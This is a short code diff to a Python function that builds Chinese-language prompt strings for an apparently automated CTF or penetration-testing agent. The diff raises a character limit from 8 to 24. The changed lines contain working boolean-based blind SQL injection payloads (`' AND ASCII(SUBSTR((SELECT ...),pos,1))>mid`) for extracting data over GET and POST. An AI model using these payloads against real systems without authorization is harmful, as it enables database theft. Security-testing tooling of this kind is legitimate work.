@@ -288,13 +288,13 @@ def _build_dod_stage(
         if meth == "POST":
             return (
                 base_ctf
-                + "POST 盲注提取调 `run_verify_script` 用速率安全的 `bisect_ascii`（单次≤8字符）：\n"
-                "  `s = bisect_ascii(lambda pos, mid: len(client.post(url, data={'字段': f\"前缀' AND ASCII(SUBSTR((SELECT ...),{pos},1))>{mid}#\"}).text)==真值长度, max_chars=8, start_pos=1); print(s)`"
+                + "POST 盲注提取调 `run_verify_script` 用速率安全的 `bisect_ascii`（单次≤24字符）：\n"
+                "  `s = bisect_ascii(lambda pos, mid: len(client.post(url, data={'字段': f\"前缀' AND ASCII(SUBSTR((SELECT ...),{pos},1))>{mid}#\"}).text)==真值长度, max_chars=24, start_pos=1); print(s)`"
             )
         return (
             base_ctf
-            + "盲注提取调 `run_verify_script` 用速率安全的 `bisect_ascii`（单次≤8字符）：\n"
-            "  `s = bisect_ascii(lambda pos, mid: '真特征' in client.get(url, params={'p': f\"基准' AND ASCII(SUBSTR((SELECT ...),{pos},1))>{mid}-- -\"}).text, max_chars=8, start_pos=1); print(s)`"
+            + "盲注提取调 `run_verify_script` 用速率安全的 `bisect_ascii`（单次≤24字符）：\n"
+            "  `s = bisect_ascii(lambda pos, mid: '真特征' in client.get(url, params={'p': f\"基准' AND ASCII(SUBSTR((SELECT ...),{pos},1))>{mid}-- -\"}).text, max_chars=24, start_pos=1); print(s)`"
         )
     if skill_key == "auth_bypass":
         return (
